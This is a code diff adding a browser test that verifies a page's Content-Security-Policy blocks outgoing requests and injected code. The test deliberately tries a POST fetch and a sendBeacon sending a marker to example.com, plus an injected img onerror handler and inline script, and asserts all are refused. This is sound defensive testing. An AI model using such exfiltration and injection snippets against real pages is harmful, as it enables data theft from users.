@@ -266,6 +266,33 @@ await test('walkthrough signed out', async (page) => {
   await ctx.close();
 }
 
+console.log('\n  [the browser itself blocks sending (#65)]');
+await test('content security policy', async (page) => {
+  await page.goto(BASE);
+  await page.waitForSelector('main > *');
+  const r = await page.evaluate(async (mark) => {
+    const out = {};
+    try { await fetch('https://example.com/x?d=' + mark, { method: 'POST', body: mark }); out.fetch = 'sent'; } catch (e) { out.fetch = 'blocked'; }
+    try { await fetch('/index.html'); out.self = 'sent'; } catch (e) { out.self = 'blocked'; }
+    out.beacon = navigator.sendBeacon('https://example.com/b', mark) ? 'queued' : 'blocked';
+    const d = document.createElement('div');
+    d.innerHTML = '<img src="x" onerror="window.__inj=1">';
+    document.body.append(d);
+    const s = document.createElement('script'); s.textContent = 'window.__inj2=1'; document.body.append(s);
+    await new Promise((res) => setTimeout(res, 300));
+    out.handler = window.__inj ? 'ran' : 'blocked';
+    out.script = window.__inj2 ? 'ran' : 'blocked';
+    out.meta = !!document.querySelector('meta[http-equiv="Content-Security-Policy"][content*="connect-src \'none\'"]');
+    return out;
+  }, MARK);
+  check(r.meta, 'the page carries a Content-Security-Policy with connect-src none', 'no CSP meta tag with connect-src none');
+  check(r.fetch === 'blocked' && r.self === 'blocked', 'fetch is refused by the browser, even to the page\'s own site', 'a request was allowed: ' + JSON.stringify(r));
+  check(r.handler === 'blocked' && r.script === 'blocked', 'an injected inline handler or script does not run', 'injected code ran: ' + JSON.stringify(r));
+  await page.waitForTimeout(500);
+  check(!page.outbound.length, 'nothing left the page, not even a beacon', 'requests left the page: ' + page.outbound.map((x) => x.url).join(', '));
+  page.errors = page.errors.filter((e) => !/Content Security Policy|Failed to fetch/i.test(e));
+});
+
 await browser.close();
 server.close();
 console.log(fail ? `\n  ${fail} privacy test(s) failed\n` : '\n  all privacy tests passed\n');
